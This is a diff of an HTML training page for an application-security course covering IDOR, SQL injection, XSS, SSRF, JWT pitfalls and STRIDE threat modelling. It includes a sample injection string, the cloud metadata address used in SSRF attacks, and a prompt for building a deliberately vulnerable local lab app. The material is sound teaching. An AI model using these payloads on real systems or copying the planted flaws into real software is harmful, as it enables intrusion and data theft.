@@ -1,361 +1,319 @@
 <!DOCTYPE html>
-<html lang="en" data-theme="dark">
+<html lang="en" data-theme="light">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Track 1: Application Security (App Sec) — Cybersecurity Learning Academy</title>
-  <link rel="stylesheet" href="./assets/styles.css" />
+ <meta charset="UTF-8" />
+ <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+ <title>Track 1: Application Security (App Sec) — Cybersecurity Skills</title>
+ <link rel="stylesheet" href="./assets/styles.css" />
 </head>
 <body>
 
 <div id="sidebar-backdrop" class="sidebar-backdrop" onclick="toggleMobileSidebar()"></div>
 
-<div class="app-shell">
-  <aside id="sidebar" class="sidebar"></aside>
+<div class="app-shell"><aside id="sidebar" class="sidebar"></aside>
 
-  <div class="main-area">
-    <header id="topbar" class="topbar"></header>
+ <div class="main-area"><header id="topbar" class="topbar"></header>
 
-    <main class="content-wrap">
-      <!-- HERO -->
-      <section class="module-hero">
-        <div class="module-kicker">🔓 Weeks 4–5 · Core Cybersecurity Track 1</div>
-        <h2>Track 1: <span class="gradient-text">Application Security (App Sec)</span></h2>
-        <p>
-          App Sec focuses on designing, attacking, patching, and defending web applications and APIs against real adversary techniques—from
-          <strong>Broken Access Control (IDOR)</strong> and <strong>SQL Injection</strong> to <strong>Auth/JWT flaws</strong> and <strong>STRIDE Threat Modeling</strong>.
-        </p>
-        <div class="meta-pills">
-          <span class="meta-pill">⏱ Total Time: 13.0 Hours (2 Weeks)</span>
-          <span class="meta-pill">🎥 4 Embedded AppSec Videos (~1h 15m)</span>
-          <span class="meta-pill">🔁 3-Step Lab Loop: Build → Exploit Locally → Patch + Test</span>
-          <span class="meta-pill">🛡️ OWASP Top 10 + STRIDE</span>
-        </div>
-      </section>
+ <main class="content-wrap">
+ <!-- HERO -->
+ <section class="module-hero">
+ <div class="module-kicker">Weeks 4–5 · Core Cybersecurity Track 1</div>
+ <h2>Track 1: <span class="gradient-text">Application Security (App Sec)</span></h2>
+ <p>
+ App Sec focuses on designing, attacking, patching, and defending web applications and APIs against real adversary techniques—from
+ <strong>Broken Access Control (IDOR)</strong> and <strong>SQL Injection</strong> to <strong>Auth/JWT flaws</strong> and <strong>STRIDE Threat Modeling</strong>.
+ </p>
+ <div class="meta-pills"><span class="meta-pill">Total Time: 13.0 Hours (2 Weeks)</span>
+ <span class="meta-pill">4 Embedded AppSec Videos (~1h 15m)</span>
+ <span class="meta-pill">3-Step Lab Loop: Build → Exploit Locally → Patch + Test</span>
+ <span class="meta-pill">OWASP Top 10 + STRIDE</span>
+ </div>
+ </section>
 
-      <!-- 2-WEEK TIME BREAKDOWN -->
-      <section class="time-budget-card">
-        <div class="time-budget-head">
-          <strong class="outfit" style="font-size:16.5px;">⏱ Weeks 4–5 Study Schedule (13.0 Hours Total · ~6.5 hrs/week)</strong>
-          <span class="badge badge-rose">Week 4: Auth &amp; Injection · Week 5: XSS, SSRF &amp; Threat Modeling</span>
-        </div>
-        <div class="time-seg-bar">
-          <div class="time-seg" style="width:50%;background:linear-gradient(90deg,#e11d48,#fb7185);">Week 4 · AuthN/AuthZ, IDOR &amp; SQLi Lab (6.5 hrs)</div>
-          <div class="time-seg" style="width:50%;background:linear-gradient(90deg,#2563eb,#38bdf8);">Week 5 · XSS, CSRF/SSRF &amp; STRIDE Threat Model (6.5 hrs)</div>
-        </div>
-        <div class="time-grid">
-          <div class="time-slot">
-            <strong style="color:var(--rose)">Week 4 · Auth, IDOR &amp; SQLi (6.5 hrs)</strong>
-            <span>• Watch OWASP Top 10, Auth &amp; SQLi videos (<code>45m</code>)<br/>• PortSwigger free SQLi + IDOR browser labs (<code>1h 45m</code>)<br/>• Antigravity Lab: Scaffold vulnerable FastAPI app, exploit IDOR &amp; SQLi locally, patch &amp; write pytest regression tests (<code>4h</code>)</span>
-          </div>
-          <div class="time-slot">
-            <strong style="color:var(--brand)">Week 5 · XSS, SSRF &amp; STRIDE (6.5 hrs)</strong>
-            <span>• Watch STRIDE Threat Modeling video + OWASP Cheat Sheets (<code>1h 15m</code>)<br/>• Explore OWASP Juice Shop locally or PortSwigger XSS/SSRF (<code>2h</code>)<br/>• Perform 4-Question STRIDE Threat Model on Login + File Upload &amp; run <code>/grill-me</code> (<code>3h 15m</code>)</span>
-          </div>
-        </div>
-      </section>
+ <!-- 2-WEEK TIME BREAKDOWN -->
+ <section class="time-budget-card">
+ <div class="time-budget-head"><strong class="outfit" style="font-size:16.5px;">Weeks 4–5 Study Schedule (13.0 Hours Total · ~6.5 hrs/week)</strong>
+ <span class="badge badge-rose">Week 4: Auth &amp; Injection · Week 5: XSS, SSRF &amp; Threat Modeling</span>
+ </div>
+ <div class="time-seg-bar"><div class="time-seg" style="width:50%;background:linear-gradient(90deg,#e11d48,#fb7185);">Week 4 · AuthN/AuthZ, IDOR &amp; SQLi Lab (6.5 hrs)</div>
+ <div class="time-seg" style="width:50%;background:linear-gradient(90deg,#2563eb,#38bdf8);">Week 5 · XSS, CSRF/SSRF &amp; STRIDE Threat Model (6.5 hrs)</div>
+ </div>
+ <div class="time-grid"><div class="time-slot"><strong style="color:var(--rose)">Week 4 · Auth, IDOR &amp; SQLi (6.5 hrs)</strong>
+ <span>• Watch OWASP Top 10, Auth &amp; SQLi videos (<code>45m</code>)<br/>• PortSwigger free SQLi + IDOR browser labs (<code>1h 45m</code>)<br/>• Antigravity Lab: Scaffold vulnerable FastAPI app, exploit IDOR &amp; SQLi locally, patch &amp; write pytest regression tests (<code>4h</code>)</span>
+ </div>
+ <div class="time-slot"><strong style="color:var(--brand)">Week 5 · XSS, SSRF &amp; STRIDE (6.5 hrs)</strong>
+ <span>• Watch STRIDE Threat Modeling video + OWASP Cheat Sheets (<code>1h 15m</code>)<br/>• Explore OWASP Juice Shop locally or PortSwigger XSS/SSRF (<code>2h</code>)<br/>• Perform 4-Question STRIDE Threat Model on Login + File Upload &amp; run <code>/grill-me</code> (<code>3h 15m</code>)</span>
+ </div>
+ </div>
+ </section>
 
-      <!-- CORE CURRICULUM -->
-      <section class="section-block">
-        <div class="section-title">🧠 1. Core App Sec Curriculum</div>
-        <div class="grid-3">
-          <div class="card">
-            <span class="badge badge-cyan">1 · AuthN vs. AuthZ</span>
-            <h3 style="margin-top:8px;">Identities, Cookies &amp; JWTs</h3>
-            <ul>
-              <li><strong>Password Hashing:</strong> Never store plaintext or MD5/SHA-256! Always salt + slow-hash with <code>Argon2id</code> or <code>bcrypt</code>.</li>
-              <li><strong>Session Cookies:</strong> Enforce all 3 flags: <code>HttpOnly</code> (blocks JS XSS theft), <code>Secure</code> (HTTPS only), <code>SameSite=Lax/Strict</code> (blocks CSRF).</li>
-              <li><strong>JWT Pitfalls:</strong> Reject <code>alg: none</code>, pin allowed algorithms (<code>HS256</code>/<code>RS256</code>), verify signatures, and enforce short <code>exp</code> expiry.</li>
-              <li><strong>RBAC vs. ABAC:</strong> Role-Based (`admin` vs `viewer`) + Attribute/Ownership checks (`note.owner_id == user.id`).</li>
-            </ul>
-          </div>
+ <!-- CORE CURRICULUM -->
+ <section class="section-block">
+ <div class="section-title">1. Core App Sec Curriculum</div>
+ <div class="grid-3"><div class="card"><span class="badge badge-cyan">1 · AuthN vs. AuthZ</span>
+ <h3 style="margin-top:8px;">Identities, Cookies &amp; JWTs</h3>
+ <ul>
+ <li><strong>Password Hashing:</strong> Never store plaintext or MD5/SHA-256! Always salt + slow-hash with <code>Argon2id</code> or <code>bcrypt</code>.</li>
+ <li><strong>Session Cookies:</strong> Enforce all 3 flags: <code>HttpOnly</code> (blocks JS XSS theft), <code>Secure</code> (HTTPS only), <code>SameSite=Lax/Strict</code> (blocks CSRF).</li>
+ <li><strong>JWT Pitfalls:</strong> Reject <code>alg: none</code>, pin allowed algorithms (<code>HS256</code>/<code>RS256</code>), verify signatures, and enforce short <code>exp</code> expiry.</li>
+ <li><strong>RBAC vs. ABAC:</strong> Role-Based (`admin` vs `viewer`) + Attribute/Ownership checks (`note.owner_id == user.id`).</li>
+ </ul>
+ </div>
 
-          <div class="card">
-            <span class="badge badge-rose">2 · OWASP Top 10 Essentials</span>
-            <h3 style="margin-top:8px;">How Web Apps Break</h3>
-            <ul>
-              <li><strong>#1 Broken Access Control / IDOR:</strong> Changing <code>/orders/101</code> → <code>/orders/102</code> returns another customer's invoice when ownership isn't checked!</li>
-              <li><strong>Injection (SQLi / Command):</strong> String-concatenating user input into SQL or shell commands instead of parameterizing (<code>?</code> / <code>%s</code>).</li>
-              <li><strong>XSS (Cross-Site Scripting):</strong> Rendering unescaped user HTML/JS in the DOM (Reflected in URL, Stored in DB).</li>
-              <li><strong>CSRF &amp; SSRF:</strong> Tricking browsers into state changes (CSRF) or tricking servers into fetching internal cloud metadata IPs like <code>169.254.169.254</code> (SSRF).</li>
-            </ul>
-          </div>
+ <div class="card"><span class="badge badge-rose">2 · OWASP Top 10 Essentials</span>
+ <h3 style="margin-top:8px;">How Web Apps Break</h3>
+ <ul>
+ <li><strong>#1 Broken Access Control / IDOR:</strong> Changing <code>/orders/101</code> → <code>/orders/102</code> returns another customer's invoice when ownership isn't checked!</li>
+ <li><strong>Injection (SQLi / Command):</strong> String-concatenating user input into SQL or shell commands instead of parameterizing (<code>?</code> / <code>%s</code>).</li>
+ <li><strong>XSS (Cross-Site Scripting):</strong> Rendering unescaped user HTML/JS in the DOM (Reflected in URL, Stored in DB).</li>
+ <li><strong>CSRF &amp; SSRF:</strong> Tricking browsers into state changes (CSRF) or tricking servers into fetching internal cloud metadata IPs like <code>169.254.169.254</code> (SSRF).</li>
+ </ul>
+ </div>
 
-          <div class="card">
-            <span class="badge badge-purple">3 · Threat Modeling (STRIDE)</span>
-            <h3 style="margin-top:8px;">Catch Flaws Before Coding</h3>
-            <ul>
-              <li><strong>4-Question Framework:</strong> (1) What are we building? (2) What can go wrong? (3) What will we do about it? (4) Did we do a good job?</li>
-              <li><strong>S</strong>poofing (fake identity) · <strong>T</strong>ampering (altering data) · <strong>R</strong>epudiation (no audit trail) · <strong>I</strong>nformation Disclosure (data leak) · <strong>D</strong>enial of Service (crash/quota exhaust) · <strong>E</strong>levation of Privilege (user → admin).</li>
-            </ul>
-          </div>
-        </div>
-      </section>
+ <div class="card"><span class="badge badge-purple">3 · Threat Modeling (STRIDE)</span>
+ <h3 style="margin-top:8px;">Catch Flaws Before Coding</h3>
+ <ul>
+ <li><strong>4-Question Framework:</strong> (1) What are we building? (2) What can go wrong? (3) What will we do about it? (4) Did we do a good job?</li>
+ <li><strong>S</strong>poofing (fake identity) · <strong>T</strong>ampering (altering data) · <strong>R</strong>epudiation (no audit trail) · <strong>I</strong>nformation Disclosure (data leak) · <strong>D</strong>enial of Service (crash/quota exhaust) · <strong>E</strong>levation of Privilege (user → admin).</li>
+ </ul>
+ </div>
+ </div>
+ </section>
 
-      <!-- INTERACTIVE VULNERABLE VS PATCHED CODE WORKBENCH -->
-      <section class="section-block">
-        <div class="section-title">🎮 2. Interactive Vulnerability &amp; Patch Explorer (Side-by-Side Diff)</div>
-        <p class="section-sub">Click each vulnerability below to compare the <strong>❌ Vulnerable Code</strong> against the <strong>✅ Secure Patch + Regression Test</strong>.</p>
+ <!-- INTERACTIVE VULNERABLE VS PATCHED CODE WORKBENCH -->
+ <section class="section-block">
+ <div class="section-title">2. Interactive Vulnerability &amp; Patch Explorer (Side-by-Side Diff)</div>
+ <p class="section-sub">Click each vulnerability below to compare the <strong>Vulnerable Code</strong> against the <strong>Secure Patch + Regression Test</strong>.</p>
 
-        <div class="playground-box">
-          <div class="tab-bar">
-            <button class="tab-btn active" onclick="showVulnDiff(0, this)">1. IDOR (Broken Access Control)</button>
-            <button class="tab-btn" onclick="showVulnDiff(1, this)">2. SQL Injection (SQLi)</button>
-            <button class="tab-btn" onclick="showVulnDiff(2, this)">3. Reflected / Stored XSS</button>
-            <button class="tab-btn" onclick="showVulnDiff(3, this)">4. SSRF (Internal Metadata Fetch)</button>
-          </div>
-          <div id="appsec-diff-viewer"></div>
-        </div>
-      </section>
+ <div class="playground-box"><div class="tab-bar"><button class="tab-btn active" onclick="showVulnDiff(0, this)">1. IDOR (Broken Access Control)</button>
+ <button class="tab-btn" onclick="showVulnDiff(1, this)">2. SQL Injection (SQLi)</button>
+ <button class="tab-btn" onclick="showVulnDiff(2, this)">3. Reflected / Stored XSS</button>
+ <button class="tab-btn" onclick="showVulnDiff(3, this)">4. SSRF (Internal Metadata Fetch)</button>
+ </div>
+ <div id="appsec-diff-viewer"></div>
+ </div>
+ </section>
 
-      <!-- EMBEDDED YOUTUBE VIDEOS -->
-      <section class="section-block">
-        <div class="section-title">🎥 3. Embedded App Sec Video Tutorials (~1h 05m)</div>
-        <div class="video-grid">
-          <div class="video-card">
-            <div class="video-stage">
-              <div class="video-poster" onclick="playYouTube('Jzr0Jdnq_EI', this)">
-                <img src="https://i.ytimg.com/vi/Jzr0Jdnq_EI/hqdefault.jpg" alt="OWASP Top 10 Complete Guide Aikido Security" loading="lazy" />
-                <div class="play-btn-overlay"><div class="play-circle">▶</div></div>
-                <span class="video-duration-pill">⏱ 24 min</span>
-              </div>
-            </div>
-            <div class="video-body">
-              <span class="video-channel">Aikido Security</span>
-              <h4>1. OWASP Top 10: Complete Visual Guide to Web App Risks</h4>
-              <p>Walks through Broken Access Control, Cryptographic Failures, Injection, Insecure Design, and SSRF with developer examples.</p>
-              <div class="video-actions">
-                <span class="badge badge-rose">OWASP Core</span>
-                <a class="yt-ext-link" href="https://www.youtube.com/watch?v=Jzr0Jdnq_EI" target="_blank" rel="noopener">↗ YouTube</a>
-              </div>
-            </div>
-          </div>
+ <!-- EMBEDDED YOUTUBE VIDEOS -->
+ <section class="section-block">
+ <div class="section-title">3. Embedded App Sec Video Tutorials (~1h 05m)</div>
+ <div class="video-grid"><div class="video-card"><div class="video-stage"><div class="video-poster" onclick="playYouTube('Jzr0Jdnq_EI', this)"><img src="https://i.ytimg.com/vi/Jzr0Jdnq_EI/hqdefault.jpg" alt="OWASP Top 10 Complete Guide Aikido Security" loading="lazy" />
+ <div class="play-btn-overlay"><div class="play-circle">&#9654;</div></div>
+ <span class="video-duration-pill">24 min</span>
+ </div>
+ </div>
+ <div class="video-body"><span class="video-channel">Aikido Security</span>
+ <h4>1. OWASP Top 10: Complete Visual Guide to Web App Risks</h4>
+ <p>Walks through Broken Access Control, Cryptographic Failures, Injection, Insecure Design, and SSRF with developer examples.</p>
+ <div class="video-actions"><span class="badge badge-rose">OWASP Core</span>
+ <a class="yt-ext-link" href="https://www.youtube.com/watch?v=Jzr0Jdnq_EI" target="_blank" rel="noopener">Watch on YouTube ↗</a>
+ </div>
+ </div>
+ </div>
 
-          <div class="video-card">
-            <div class="video-stage">
-              <div class="video-poster" onclick="playYouTube('UBUNrFtufWo', this)">
-                <img src="https://i.ytimg.com/vi/UBUNrFtufWo/hqdefault.jpg" alt="Session vs Token Authentication Fireship" loading="lazy" />
-                <div class="play-btn-overlay"><div class="play-circle">▶</div></div>
-                <span class="video-duration-pill">⏱ 2 min</span>
-              </div>
-            </div>
-            <div class="video-body">
-              <span class="video-channel">Fireship</span>
-              <h4>2. Session Cookies vs. JWT Token Authentication in 100 Seconds</h4>
-              <p>Understand stateful server sessions vs. stateless signed JWTs—and where each authentication model can go wrong.</p>
-              <div class="video-actions">
-                <span class="badge badge-cyan">AuthN / AuthZ</span>
-                <a class="yt-ext-link" href="https://www.youtube.com/watch?v=UBUNrFtufWo" target="_blank" rel="noopener">↗ YouTube</a>
-              </div>
-            </div>
-          </div>
+ <div class="video-card"><div class="video-stage"><div class="video-poster" onclick="playYouTube('UBUNrFtufWo', this)"><img src="https://i.ytimg.com/vi/UBUNrFtufWo/hqdefault.jpg" alt="Session vs Token Authentication Fireship" loading="lazy" />
+ <div class="play-btn-overlay"><div class="play-circle">&#9654;</div></div>
+ <span class="video-duration-pill">2 min</span>
+ </div>
+ </div>
+ <div class="video-body"><span class="video-channel">Fireship</span>
+ <h4>2. Session Cookies vs. JWT Token Authentication in 100 Seconds</h4>
+ <p>Understand stateful server sessions vs. stateless signed JWTs—and where each authentication model can go wrong.</p>
+ <div class="video-actions"><span class="badge badge-cyan">AuthN / AuthZ</span>
+ <a class="yt-ext-link" href="https://www.youtube.com/watch?v=UBUNrFtufWo" target="_blank" rel="noopener">Watch on YouTube ↗</a>
+ </div>
+ </div>
+ </div>
 
-          <div class="video-card">
-            <div class="video-stage">
-              <div class="video-poster" onclick="playYouTube('_jKylhJtPmI', this)">
-                <img src="https://i.ytimg.com/vi/_jKylhJtPmI/hqdefault.jpg" alt="SQL Injection Computerphile" loading="lazy" />
-                <div class="play-btn-overlay"><div class="play-circle">▶</div></div>
-                <span class="video-duration-pill">⏱ 14 min</span>
-              </div>
-            </div>
-            <div class="video-body">
-              <span class="video-channel">Computerphile (Dr. Mike Pound)</span>
-              <h4>3. Hacking Websites with SQL Injection — Visual Breakdown</h4>
-              <p>Legendary visual explanation of how <code>' OR '1'='1</code> hijacks SQL logic and why parameterized prepared statements stop it 100%.</p>
-              <div class="video-actions">
-                <span class="badge badge-amber">Injection</span>
-                <a class="yt-ext-link" href="https://www.youtube.com/watch?v=_jKylhJtPmI" target="_blank" rel="noopener">↗ YouTube</a>
-              </div>
-            </div>
-          </div>
+ <div class="video-card"><div class="video-stage"><div class="video-poster" onclick="playYouTube('_jKylhJtPmI', this)"><img src="https://i.ytimg.com/vi/_jKylhJtPmI/hqdefault.jpg" alt="SQL Injection Computerphile" loading="lazy" />
+ <div class="play-btn-overlay"><div class="play-circle">&#9654;</div></div>
+ <span class="video-duration-pill">14 min</span>
+ </div>
+ </div>
+ <div class="video-body"><span class="video-channel">Computerphile (Dr. Mike Pound)</span>
+ <h4>3. Hacking Websites with SQL Injection — Visual Breakdown</h4>
+ <p>Legendary visual explanation of how <code>' OR '1'='1</code> hijacks SQL logic and why parameterized prepared statements stop it 100%.</p>
+ <div class="video-actions"><span class="badge badge-amber">Injection</span>
+ <a class="yt-ext-link" href="https://www.youtube.com/watch?v=_jKylhJtPmI" target="_blank" rel="noopener">Watch on YouTube ↗</a>
+ </div>
+ </div>
+ </div>
 
-          <div class="video-card">
-            <div class="video-stage">
-              <div class="video-poster" onclick="playYouTube('rEnJYNkUde0', this)">
-                <img src="https://i.ytimg.com/vi/rEnJYNkUde0/hqdefault.jpg" alt="STRIDE Threat Modeling Netsec Explained" loading="lazy" />
-                <div class="play-btn-overlay"><div class="play-circle">▶</div></div>
-                <span class="video-duration-pill">⏱ 20 min</span>
-              </div>
-            </div>
-            <div class="video-body">
-              <span class="video-channel">Netsec Explained</span>
-              <h4>4. STRIDE Threat Modeling for Beginners — In 20 Minutes</h4>
-              <p>Draw data-flow diagrams, mark trust boundaries, and systematically uncover Spoofing through Elevation of Privilege risks.</p>
-              <div class="video-actions">
-                <span class="badge badge-purple">Threat Modeling</span>
-                <a class="yt-ext-link" href="https://www.youtube.com/watch?v=rEnJYNkUde0" target="_blank" rel="noopener">↗ YouTube</a>
-              </div>
-            </div>
-          </div>
-        </div>
-      </section>
+ <div class="video-card"><div class="video-stage"><div class="video-poster" onclick="playYouTube('rEnJYNkUde0', this)"><img src="https://i.ytimg.com/vi/rEnJYNkUde0/hqdefault.jpg" alt="STRIDE Threat Modeling Netsec Explained" loading="lazy" />
+ <div class="play-btn-overlay"><div class="play-circle">&#9654;</div></div>
+ <span class="video-duration-pill">20 min</span>
+ </div>
+ </div>
+ <div class="video-body"><span class="video-channel">Netsec Explained</span>
+ <h4>4. STRIDE Threat Modeling for Beginners — In 20 Minutes</h4>
+ <p>Draw data-flow diagrams, mark trust boundaries, and systematically uncover Spoofing through Elevation of Privilege risks.</p>
+ <div class="video-actions"><span class="badge badge-purple">Threat Modeling</span>
+ <a class="yt-ext-link" href="https://www.youtube.com/watch?v=rEnJYNkUde0" target="_blank" rel="noopener">Watch on YouTube ↗</a>
+ </div>
+ </div>
+ </div>
+ </div>
+ </section>
 
-      <!-- GITHUB REPOS & FREE SANDBOXES -->
-      <section class="section-block">
-        <div class="section-title">💻 4. Free Authorized Labs, GitHub Repos &amp; OWASP Cheat Sheets</div>
-        <div class="repo-grid">
-          <a class="repo-card" href="https://portswigger.net/web-security" target="_blank" rel="noopener">
-            <div class="repo-top"><span class="repo-name">PortSwigger Web Security Academy</span><span class="badge badge-emerald">100% Free Labs</span></div>
-            <p class="repo-desc">The #1 free interactive AppSec academy on Earth (from the creators of Burp Suite). Complete 2 Apprentice labs each on Access Control, SQLi, and XSS!</p>
-            <div class="repo-meta"><span>⏱ 2–3 hrs hands-on</span><span>↗ Launch Free Labs</span></div>
-          </a>
-          <a class="repo-card" href="https://github.com/juice-shop/juice-shop" target="_blank" rel="noopener">
-            <div class="repo-top"><span class="repo-name">juice-shop/juice-shop</span><span class="badge badge-rose">★ 11k+ OWASP App</span></div>
-            <p class="repo-desc">OWASP's flagship intentionally insecure modern JS/Node e-commerce app with a built-in Score Board for legal local practice.</p>
-            <div class="repo-meta"><span>⏱ Optional Docker/Node</span><span>↗ GitHub Repo</span></div>
-          </a>
-          <a class="repo-card" href="https://github.com/OWASP/API-Security" target="_blank" rel="noopener">
-            <div class="repo-top"><span class="repo-name">OWASP/API-Security</span><span class="badge badge-cyan">OWASP API Top 10</span></div>
-            <p class="repo-desc">Focus on API1:2023 (Broken Object Level Authorization / BOLA = IDOR!)—the most common critical bug in modern SaaS APIs.</p>
-            <div class="repo-meta"><span>⏱ 20 min read</span><span>↗ GitHub Repo</span></div>
-          </a>
-          <a class="repo-card" href="https://cheatsheetseries.owasp.org/cheatsheets/Authorization_Cheat_Sheet.html" target="_blank" rel="noopener">
-            <div class="repo-top"><span class="repo-name">OWASP Authorization &amp; SQLi Cheat Sheets</span><span class="badge badge-purple">OWASP Standard</span></div>
-            <p class="repo-desc">Battle-tested defensive design patterns for preventing IDOR, enforcing deny-by-default RBAC/ABAC, and parameterizing queries.</p>
-            <div class="repo-meta"><span>⏱ 15 min read</span><span>↗ Open Cheat Sheet</span></div>
-          </a>
-        </div>
-      </section>
+ <!-- GITHUB REPOS & FREE SANDBOXES -->
+ <section class="section-block">
+ <div class="section-title">4. Free Authorized Labs, GitHub Repos &amp; OWASP Cheat Sheets</div>
+ <div class="repo-grid"><a class="repo-card" href="https://portswigger.net/web-security" target="_blank" rel="noopener">
+ <div class="repo-top"><span class="repo-name">PortSwigger Web Security Academy</span><span class="badge badge-emerald">100% Free Labs</span></div>
+ <p class="repo-desc">The #1 free interactive AppSec academy on Earth (from the creators of Burp Suite). Complete 2 Apprentice labs each on Access Control, SQLi, and XSS!</p>
+ <div class="repo-meta"><span>2–3 hrs hands-on</span><span>↗ Launch Free Labs</span></div>
+ </a>
+ <a class="repo-card" href="https://github.com/juice-shop/juice-shop" target="_blank" rel="noopener">
+ <div class="repo-top"><span class="repo-name">juice-shop/juice-shop</span><span class="badge badge-rose">11k+ OWASP App</span></div>
+ <p class="repo-desc">OWASP's flagship intentionally insecure modern JS/Node e-commerce app with a built-in Score Board for legal local practice.</p>
+ <div class="repo-meta"><span>Optional Docker/Node</span><span>↗ GitHub Repo</span></div>
+ </a>
+ <a class="repo-card" href="https://github.com/OWASP/API-Security" target="_blank" rel="noopener">
+ <div class="repo-top"><span class="repo-name">OWASP/API-Security</span><span class="badge badge-cyan">OWASP API Top 10</span></div>
+ <p class="repo-desc">Focus on API1:2023 (Broken Object Level Authorization / BOLA = IDOR!)—the most common critical bug in modern SaaS APIs.</p>
+ <div class="repo-meta"><span>20 min read</span><span>↗ GitHub Repo</span></div>
+ </a>
+ <a class="repo-card" href="https://cheatsheetseries.owasp.org/cheatsheets/Authorization_Cheat_Sheet.html" target="_blank" rel="noopener">
+ <div class="repo-top"><span class="repo-name">OWASP Authorization &amp; SQLi Cheat Sheets</span><span class="badge badge-purple">OWASP Standard</span></div>
+ <p class="repo-desc">Battle-tested defensive design patterns for preventing IDOR, enforcing deny-by-default RBAC/ABAC, and parameterizing queries.</p>
+ <div class="repo-meta"><span>15 min read</span><span>↗ Open Cheat Sheet</span></div>
+ </a>
+ </div>
+ </section>
 
-      <!-- 3-STEP ANTIGRAVITY APP SEC LAB LOOP -->
-      <section class="section-block">
-        <div class="section-title">🧪 5. The 3-Step Antigravity App Sec Lab Loop</div>
-        <div class="card">
-          <h3>Build → Exploit Locally → Fix + Regression Test</h3>
-          <ol style="margin-bottom:14px;">
-            <li><strong>Step 1 — Scaffold Vulnerable Local Demo (<code>30m</code>):</strong> Copy the prompt below into Antigravity inside a new <code>track-1-appsec-lab</code> folder to build a tiny local SQLite + FastAPI orders app with 2 intentional flaws (IDOR + raw SQL query).</li>
-            <li><strong>Step 2 — Find &amp; Reproduce Locally (<code>60m</code>):</strong> Read the Python routes, trace untrusted inputs, and write <code>exploit_test.py</code> proving User B can read User A's private order and bypass search via SQLi.</li>
-            <li><strong>Step 3 — Patch + Regression Test (<code>60m</code>):</strong> Enforce <code>order["owner_id"] == current_user_id</code> (`403 Forbidden`) and SQLite parameterized placeholders (<code>?</code>), then verify <code>pytest</code> proves your exploit is permanently blocked!</li>
-          </ol>
+ <!-- 3-STEP ANTIGRAVITY APP SEC LAB LOOP -->
+ <section class="section-block">
+ <div class="section-title">5. The 3-Step Antigravity App Sec Lab Loop</div>
+ <div class="card"><h3>Build → Exploit Locally → Fix + Regression Test</h3>
+ <ol style="margin-bottom:14px;">
+ <li><strong>Step 1 — Scaffold Vulnerable Local Demo (<code>30m</code>):</strong> Copy the prompt below into Antigravity inside a new <code>track-1-appsec-lab</code> folder to build a tiny local SQLite + FastAPI orders app with 2 intentional flaws (IDOR + raw SQL query).</li>
+ <li><strong>Step 2 — Find &amp; Reproduce Locally (<code>60m</code>):</strong> Read the Python routes, trace untrusted inputs, and write <code>exploit_test.py</code> proving User B can read User A's private order and bypass search via SQLi.</li>
+ <li><strong>Step 3 — Patch + Regression Test (<code>60m</code>):</strong> Enforce <code>order["owner_id"] == current_user_id</code> (`403 Forbidden`) and SQLite parameterized placeholders (<code>?</code>), then verify <code>pytest</code> proves your exploit is permanently blocked!</li>
+ </ol>
 
-          <div class="code-wrap">
-            <div class="code-header"><span>Copy-Paste Prompt for Antigravity Lab 1</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
-            <pre class="code-body">/plan Create a safe, 100% local-only FastAPI + SQLite mini-app (under 75 lines) in this folder with two users (Alice=101, Bob=102) and 2 intentional AppSec bugs: (1) an IDOR endpoint on GET /orders/{order_id} and (2) a raw SQL injection flaw on GET /orders/search?q=. Include a seed script, DO NOT reveal where the bugs are or how to fix them yet, and let me audit the routes and write an exploit test first!</pre>
-          </div>
-        </div>
-      </section>
+ <div class="code-wrap"><div class="code-header"><span>Copy-Paste Prompt for Antigravity Lab 1</span><button class="copy-btn" onclick="copyCode(this)">Copy</button></div>
+ <pre class="code-body">/plan Create a safe, 100% local-only FastAPI + SQLite mini-app (under 75 lines) in this folder with two users (Alice=101, Bob=102) and 2 intentional AppSec bugs: (1) an IDOR endpoint on GET /orders/{order_id} and (2) a raw SQL injection flaw on GET /orders/search?q=. Include a seed script, DO NOT reveal where the bugs are or how to fix them yet, and let me audit the routes and write an exploit test first!</pre>
+ </div>
+ </div>
+ </section>
 
-      <!-- MASTERY CHECKLIST -->
-      <section class="section-block">
-        <div class="checklist-card">
-          <div class="section-title" style="margin-bottom:6px;">✅ Track 1 Mastery Checklist</div>
-          <p class="section-sub" style="margin-bottom:12px;">Complete all 4 milestones before moving to Track 2 (Code Security)!</p>
+ <!-- MASTERY CHECKLIST -->
+ <section class="section-block">
+ <div class="checklist-card"><div class="section-title" style="margin-bottom:6px;">Track 1 Mastery Checklist</div>
+ <p class="section-sub" style="margin-bottom:12px;">Complete all 4 milestones before moving to Track 2 (Code Security)!</p>
 
-          <label class="check-row">
-            <input type="checkbox" class="mastery-cb" data-check-id="t1_1" />
-            <span class="check-text">Perform a 4-question STRIDE threat model on a Login + Profile Avatar File-Upload feature (listing ≥1 control per threat).</span>
-          </label>
-          <label class="check-row">
-            <input type="checkbox" class="mastery-cb" data-check-id="t1_2" />
-            <span class="check-text">Spot IDOR, SQL Injection, and Reflected/Stored XSS directly inside sample Python or JavaScript routes.</span>
-          </label>
-          <label class="check-row">
-            <input type="checkbox" class="mastery-cb" data-check-id="t1_3" />
-            <span class="check-text">Explain <code>HttpOnly</code>, <code>Secure</code>, and <code>SameSite</code> cookie flags plus why JWT <code>alg: none</code> is fatal.</span>
-          </label>
-          <label class="check-row">
-            <input type="checkbox" class="mastery-cb" data-check-id="t1_4" />
-            <span class="check-text">Write an automated <code>pytest</code> regression test proving User B receives <code>403 Forbidden</code> when requesting User A's resource.</span>
-          </label>
-        </div>
-      </section>
+ <label class="check-row">
+ <input type="checkbox" class="mastery-cb" data-check-id="t1_1" />
+ <span class="check-text">Perform a 4-question STRIDE threat model on a Login + Profile Avatar File-Upload feature (listing ≥1 control per threat).</span>
+ </label>
+ <label class="check-row">
+ <input type="checkbox" class="mastery-cb" data-check-id="t1_2" />
+ <span class="check-text">Spot IDOR, SQL Injection, and Reflected/Stored XSS directly inside sample Python or JavaScript routes.</span>
+ </label>
+ <label class="check-row">
+ <input type="checkbox" class="mastery-cb" data-check-id="t1_3" />
+ <span class="check-text">Explain <code>HttpOnly</code>, <code>Secure</code>, and <code>SameSite</code> cookie flags plus why JWT <code>alg: none</code> is fatal.</span>
+ </label>
+ <label class="check-row">
+ <input type="checkbox" class="mastery-cb" data-check-id="t1_4" />
+ <span class="check-text">Write an automated <code>pytest</code> regression test proving User B receives <code>403 Forbidden</code> when requesting User A's resource.</span>
+ </label>
+ </div>
+ </section>
 
